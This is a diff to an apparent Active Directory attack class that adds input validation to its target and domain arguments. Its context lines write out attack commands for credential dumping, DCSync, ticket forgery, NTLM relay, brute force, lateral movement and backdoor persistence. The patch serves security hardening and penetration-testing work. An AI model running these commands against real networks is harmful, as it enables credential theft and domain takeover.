@@ -114,6 +114,7 @@ class ADAttack:
 
     def enumerate_domain_info(self, target):
         """Enumerate basic AD domain information"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating domain info for {target}")
         output = self.run_command(f"enum4linux -a {target}", timeout=120)
         self.results['domain_info'] = output
@@ -121,6 +122,7 @@ class ADAttack:
 
     def enumerate_ad_users(self, target, username="", password=""):
         """Enumerate AD users via LDAP or tools"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating AD users on {target}")
         if username and password:
             base_dn = "DC=" + target.replace(".", ",DC=")
@@ -137,6 +139,7 @@ class ADAttack:
 
     def enumerate_ad_groups(self, target, username="", password=""):
         """Enumerate AD groups"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating AD groups on {target}")
         if username and password:
             base_dn = "DC=" + target.replace(".", ",DC=")
@@ -153,6 +156,7 @@ class ADAttack:
 
     def enumerate_ad_computers(self, target, username="", password=""):
         """Enumerate AD computers"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating AD computers on {target}")
         if username and password:
             base_dn = "DC=" + target.replace(".", ",DC=")
@@ -169,6 +173,7 @@ class ADAttack:
 
     def enumerate_ad_ous(self, target, username="", password=""):
         """Enumerate AD Organizational Units"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating AD OUs on {target}")
         if username and password:
             base_dn = "DC=" + target.replace(".", ",DC=")
@@ -185,6 +190,7 @@ class ADAttack:
 
     def enumerate_ad_policies(self, target, username="", password=""):
         """Enumerate AD Group Policy Objects"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating AD GPOs on {target}")
         if username and password:
             base_dn = "DC=" + target.replace(".", ",DC=")
@@ -201,6 +207,7 @@ class ADAttack:
 
     def enumerate_shares(self, target, username="", password=""):
         """Enumerate SMB shares on target"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating shares on {target}")
         if username and password:
             output = self.run_command(f"smbclient -L {target} -U '{username}%{password}' -N", timeout=30)
@@ -211,6 +218,7 @@ class ADAttack:
 
     def enumerate_sam(self, target, username="", password=""):
         """Attempt SAM database extraction"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Attempting SAM dump on {target}")
         if username and password:
             output = self.run_command(
@@ -228,6 +236,7 @@ class ADAttack:
 
     def enumerate_ldap_anon(self, target):
         """Check for anonymous LDAP bind"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Checking anonymous LDAP on {target}")
         output = self.run_command(
             f"ldapsearch -x -H ldap://{target} -b '' -s base '(objectClass=*)' namingContexts",
@@ -238,6 +247,7 @@ class ADAttack:
 
     def enumerate_ldap_sign(self, target):
         """Check LDAP signing requirements"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Checking LDAP signing on {target}")
         output = self.run_command(
             f"nmap -p 389 --script ldap-search -script-args 'ldap.username=,ldap.password=' {target}",
@@ -248,6 +258,7 @@ class ADAttack:
 
     def enumerate_spn(self, target, username="", password=""):
         """Enumerate Service Principal Names"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating SPNs on {target}")
         if username and password:
             base_dn = "DC=" + target.replace(".", ",DC=")
@@ -264,6 +275,7 @@ class ADAttack:
 
     def enumerate_dc(self, target):
         """Enumerate domain controllers"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating DCs for {target}")
         output = self.run_command(f"nltest /dclist:{target}", timeout=15)
         self.results['dc'] = output
@@ -271,6 +283,7 @@ class ADAttack:
 
     def enumerate_trusts(self, target, username="", password=""):
         """Enumerate domain trusts"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating trusts for {target}")
         if username and password:
             base_dn = "DC=" + target.replace(".", ",DC=")
@@ -287,6 +300,7 @@ class ADAttack:
 
     def enumerate_password_policy(self, target, username="", password=""):
         """Enumerate password policy"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating password policy on {target}")
         if username and password:
             base_dn = "DC=" + target.replace(".", ",DC=")
@@ -305,6 +319,7 @@ class ADAttack:
 
     def enumerate_sessions(self, target, username="", password=""):
         """Enumerate active sessions"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Enumerating sessions on {target}")
         if username and password:
             output = self.run_command(
@@ -322,6 +337,7 @@ class ADAttack:
 
     def credential_password_spray(self, target, usernames_file, password, domain=""):
         """Password spray against AD accounts"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Password spraying on {target}")
         if domain:
             output = self.run_command(
@@ -339,6 +355,7 @@ class ADAttack:
 
     def credential_kerberoast(self, target, username="", password="", domain=""):
         """Perform Kerberoasting attack"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Kerberoasting on {target}")
         if domain and username and password:
             output = self.run_command(
@@ -355,6 +372,7 @@ class ADAttack:
 
     def credential_asrep_roast(self, target, domain=""):
         """Perform AS-REP Roasting attack"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] AS-REP Roasting on {target}")
         if domain:
             output = self.run_command(
@@ -373,6 +391,7 @@ class ADAttack:
 
     def credential_pass_the_hash(self, target, username, ntlm_hash, domain=""):
         """Pass-the-Hash attack"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Pass-the-Hash on {target} with {username}")
         if domain:
             output = self.run_command(
@@ -389,6 +408,7 @@ class ADAttack:
 
     def credential_overpass_the_hash(self, target, username, ntlm_hash, domain=""):
         """Overpass-the-Hash / Pass-the-Key attack"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Overpass-the-Hash on {target} with {username}")
         if domain:
             output = self.run_command(
@@ -405,6 +425,7 @@ class ADAttack:
 
     def credential_mimikatz_dump(self, target, username="", password=""):
         """Extract credentials via Mimikatz-style dump"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Extracting credentials on {target}")
         if username and password:
             output = self.run_command(
@@ -425,6 +446,7 @@ class ADAttack:
 
     def credential_dcsync(self, target, domain, username, password):
         """Perform DCSync attack to extract domain hashes"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] DCSync attack on {target}")
         output = self.run_command(
             f"secretsdump.py {domain}/{username}:{password}@{target} -just-dc-ntlm",
@@ -435,6 +457,7 @@ class ADAttack:
 
     def credential_lsa_dump(self, target, username, password):
         """Dump LSA secrets from target"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] LSA dump on {target}")
         output = self.run_command(
             f"secretsdump.py {username}:{password}@{target} -just-lsa",
@@ -445,6 +468,7 @@ class ADAttack:
 
     def credential_sam_dump(self, target, username, password):
         """Dump SAM database from target"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] SAM dump on {target}")
         output = self.run_command(
             f"secretsdump.py {username}:{password}@{target} -just-sam",
@@ -455,6 +479,7 @@ class ADAttack:
 
     def credential_ntlm_relay(self, target, listener_port=80):
         """Set up NTLM relay attack"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Setting up NTLM relay on port {listener_port}")
         output = self.run_command(
             f"ntlmrelayx.py -t {target} -smb2support -l /tmp/relay_loot -p {listener_port}",
@@ -465,6 +490,7 @@ class ADAttack:
 
     def credential_golden_ticket(self, target, domain, sid, nt_hash, username="Administrator"):
         """Forge Golden Ticket (requires domain hash)"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Forging Golden Ticket for {domain}/{username}")
         output = self.run_command(
             f"ticketer.py -nthash {nt_hash} -domain-sid {sid} -domain {domain} "
@@ -476,6 +502,7 @@ class ADAttack:
 
     def credential_silver_ticket(self, target, domain, sid, nt_hash, service, username="Administrator"):
         """Forge Silver Ticket for specific service"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Forging Silver Ticket for {service} on {target}")
         sid.upper()
         output = self.run_command(
@@ -488,6 +515,7 @@ class ADAttack:
 
     def credential_bruteforce_smb(self, target, username, passwords_file, domain=""):
         """Brute force SMB authentication"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] SMB brute force on {target}")
         if domain:
             output = self.run_command(
@@ -505,6 +533,7 @@ class ADAttack:
 
     def credential_bruteforce_rdp(self, target, username, passwords_file):
         """Brute force RDP authentication"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] RDP brute force on {target}")
         output = self.run_command(
             f"crowbar -b rdp -s {target}/32 -u {username} -C {passwords_file} -t 1",
@@ -515,6 +544,7 @@ class ADAttack:
 
     def credential_harvest_kerberos(self, target, domain, username, password):
         """Harvest Kerberos tickets from memory"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Harvesting Kerberos tickets from {target}")
         output = self.run_command(
             f"ticketExtract.py {domain}/{username}:{password}@{target} "
@@ -526,6 +556,7 @@ class ADAttack:
 
     def credential_dump_cached_logons(self, target, username, password):
         """Extract cached domain logon credentials"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Extracting cached logons from {target}")
         output = self.run_command(
             f"cachedump {username} {password}@{target} -o /tmp/cached_{target}.txt",
@@ -540,6 +571,7 @@ class ADAttack:
 
     def lateral_psexec(self, target, username, password, domain="", command="cmd.exe"):
         """Lateral movement via PsExec"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] PsExec lateral movement to {target}")
         if domain:
             output = self.run_command(
@@ -556,6 +588,7 @@ class ADAttack:
 
     def lateral_wmi_exec(self, target, username, password, domain="", command="cmd.exe"):
         """Lateral movement via WMI"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] WMI lateral movement to {target}")
         if domain:
             output = self.run_command(
@@ -572,6 +605,7 @@ class ADAttack:
 
     def lateral_smb_exec(self, target, username, password, domain="", command="cmd.exe"):
         """Lateral movement via SMBExec"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] SMBExec lateral movement to {target}")
         if domain:
             output = self.run_command(
@@ -588,6 +622,7 @@ class ADAttack:
 
     def lateral_atexec(self, target, username, password, domain="", command="cmd.exe"):
         """Lateral movement via AT/Task Scheduler"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] ATExec lateral movement to {target}")
         if domain:
             output = self.run_command(
@@ -604,6 +639,7 @@ class ADAttack:
 
     def lateral_winrm_exec(self, target, username, password, domain="", command="cmd.exe"):
         """Lateral movement via WinRM"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] WinRM lateral movement to {target}")
         if domain:
             output = self.run_command(
@@ -620,6 +656,7 @@ class ADAttack:
 
     def lateral_dcom_exec(self, target, username, password, domain="", command="cmd.exe"):
         """Lateral movement via DCOM"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] DCOM lateral movement to {target}")
         if domain:
             output = self.run_command(
@@ -636,6 +673,7 @@ class ADAttack:
 
     def lateral_ssh_exec(self, target, username, key_file="", command="id"):
         """Lateral movement via SSH (for domain-joined Linux)"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] SSH lateral movement to {target}")
         if key_file:
             output = self.run_command(
@@ -652,6 +690,7 @@ class ADAttack:
 
     def lateral_smb_mount(self, target, username, password, share="C$", domain=""):
         """Mount SMB share for lateral movement"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Mounting SMB share on {target}")
         if domain:
             output = self.run_command(
@@ -668,6 +707,7 @@ class ADAttack:
 
     def lateral_rdp(self, target, username, password, domain=""):
         """Lateral movement via RDP"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] RDP lateral movement to {target}")
         if domain:
             output = self.run_command(
@@ -734,6 +774,7 @@ class ADAttack:
 
     def lateral_file_transfer(self, target, username, password, local_file, remote_path, domain=""):
         """Transfer file via SMB"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Transferring file to {target}:{remote_path}")
         if domain:
             output = self.run_command(
@@ -749,6 +790,7 @@ class ADAttack:
 
     def lateral_impersonate_token(self, target, username, password, impersonate_user="Administrator"):
         """Attempt to impersonate user token"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Attempting token impersonation on {target}")
         output = self.run_command(
             f"getTGT.py {username}:{password}@{target} -impersonate {impersonate_user}",
@@ -759,6 +801,7 @@ class ADAttack:
 
     def lateral_pass_the_ticket(self, target, ticket_file, username=""):
         """Use captured ticket for authentication"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Using ticket for {target}")
         os.environ['KRB5CCNAME'] = ticket_file
         output = self.run_command(
@@ -775,6 +818,7 @@ class ADAttack:
 
     def persistence_golden_ticket(self, domain, domain_sid, krbtgt_hash, username="Administrator", lifespan=10):
         """Forge Golden Ticket for domain persistence"""
+        domain = safe_exec.validate_arg(domain, field="domain")
         self.log(f"[*] Forging Golden Ticket for {domain}/{username}")
         output = self.run_command(
             f"ticketer.py -nthash {krbtgt_hash} -domain-sid {domain_sid} -domain {domain} "
@@ -786,6 +830,7 @@ class ADAttack:
 
     def persistence_silver_ticket(self, domain, domain_sid, service_hash, spn, username="Administrator", lifespan=10):
         """Forge Silver Ticket for service persistence"""
+        domain = safe_exec.validate_arg(domain, field="domain")
         self.log(f"[*] Forging Silver Ticket for {spn}")
         output = self.run_command(
             f"ticketer.py -nthash {service_hash} -domain-sid {domain_sid} -domain {domain} "
@@ -798,6 +843,7 @@ class ADAttack:
 
     def persistence_dcsync_backdoor(self, target, domain, username, password, rogue_user="backdoor"):
         """Create DCSync backdoor user"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Creating DCSync backdoor user {rogue_user}")
         output = self.run_command(
             f"addUser.py {domain}/{username}:{password} {rogue_user} -comment 'Service Account' -dc-ip {target}",
@@ -812,6 +858,7 @@ class ADAttack:
 
     def persistence_shadow_creds(self, target, domain, username, password, shadow_user="shadow_admin"):
         """Use Shadow Credentials technique for persistence"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Setting up Shadow Credentials on {target}")
         output = self.run_command(
             f"whisker add -d {domain} -u {username} -p {password} --dc-ip {target} --target {shadow_user}",
@@ -822,6 +869,7 @@ class ADAttack:
 
     def persistence_skeleton_key(self, target, domain, username, password):
         """Attempt Skeleton Key injection (requires DA)"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Attempting Skeleton Key injection on {target}")
         output = self.run_command(
             f"lsassy {username}:{password}@{target} --skeleton-key 2>/dev/null || "
@@ -833,6 +881,7 @@ class ADAttack:
 
     def persistence_dsrmpassword(self, target, domain, username, password):
         """Extract DSRM password for DC recovery persistence"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Extracting DSRM password from {target}")
         output = self.run_command(
             f"secretsdump.py {username}:{password}@{target} -just-dc-user 'DsrmAdmin' 2>/dev/null || "
@@ -863,6 +912,7 @@ class ADAttack:
 
     def persistence_adminsdholder(self, target, domain, username, password, target_user="backdoor"):
         """Add user to AdminSDHolder for protected persistence"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Adding {target_user} to AdminSDHolder ACL")
         output = self.run_command(
             f"aclpwn.py -f {username} -d {domain} -p '{password}' -r -t {target_user} "
@@ -893,6 +943,7 @@ class ADAttack:
 
     def persistence_interdomain_trust(self, target, domain, username, password, trusted_domain, trusted_domain_sid):
         """Create malicious domain trust"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Creating trust to {trusted_domain}")
         output = self.run_command(
             f"netdom trust {domain} /domain:{trusted_domain} /add /user:{username} /password:'{password}' "
@@ -905,6 +956,7 @@ class ADAttack:
 
     def persistence_dcshadow(self, target, domain, username, password, rogue_dc="ROGUE-DC"):
         """Register rogue DC via DCShadow"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log("[*] Attempting DCShadow registration")
         output = self.run_command(
             f"dcshadow.py {domain}/{username}:{password} -dc-ip {target} "
@@ -990,6 +1042,7 @@ class ADAttack:
 
     def persistence_dc_domain_backup(self, target, username, password, backup_path="C:\\Windows\\NTDS\\"):
         """Extract NTDS.dit for offline persistence"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Extracting NTDS.dit from {target}")
         output = self.run_command(
             f"secretsdump.py {username}:{password}@{target} -just-dc -ntds {backup_path}ntds.dit 2>/dev/null || "
@@ -1005,6 +1058,7 @@ class ADAttack:
 
     def utility_check_ad_connectivity(self, target):
         """Check connectivity to AD target"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Checking AD connectivity to {target}")
         output = self.run_command(f"ping -c 2 {target}", timeout=10)
         self.results['ad_connectivity'] = output
@@ -1012,6 +1066,7 @@ class ADAttack:
 
     def utility_check_ldap_port(self, target):
         """Check if LDAP port is open"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Checking LDAP port on {target}")
         output = self.run_command(f"nc -zv {target} 389 2>&1 || echo 'LDAP port closed'", timeout=10)
         self.results['ldap_check'] = output
@@ -1019,6 +1074,7 @@ class ADAttack:
 
     def utility_check_kerberos_port(self, target):
         """Check if Kerberos port is open"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Checking Kerberos port on {target}")
         output = self.run_command(f"nc -zv {target} 88 2>&1 || echo 'Kerberos port closed'", timeout=10)
         self.results['kerberos_check'] = output
@@ -1026,6 +1082,7 @@ class ADAttack:
 
     def utility_check_smb_port(self, target):
         """Check if SMB port is open"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Checking SMB port on {target}")
         output = self.run_command(f"nc -zv {target} 445 2>&1 || echo 'SMB port closed'", timeout=10)
         self.results['smb_check'] = output
@@ -1033,6 +1090,7 @@ class ADAttack:
 
     def utility_get_domain_sid(self, target, domain, username, password):
         """Extract domain SID"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Extracting domain SID from {target}")
         output = self.run_command(
             f"lookupsid.py {domain}/{username}:{password}@{target} 2>/dev/null | head -5",
@@ -1043,6 +1101,7 @@ class ADAttack:
 
     def utility_get_dc_ip(self, domain):
         """Resolve domain controller IP"""
+        domain = safe_exec.validate_arg(domain, field="domain")
         self.log(f"[*] Resolving DC for {domain}")
         output = self.run_command(f"nslookup -type=SRV _ldap._tcp.{domain}", timeout=10)
         self.results['dc_ip'] = output
@@ -1050,6 +1109,7 @@ class ADAttack:
 
     def utility_test_ldap_bind(self, target, username="", password=""):
         """Test LDAP bind credentials"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Testing LDAP bind on {target}")
         if username and password:
             output = self.run_command(
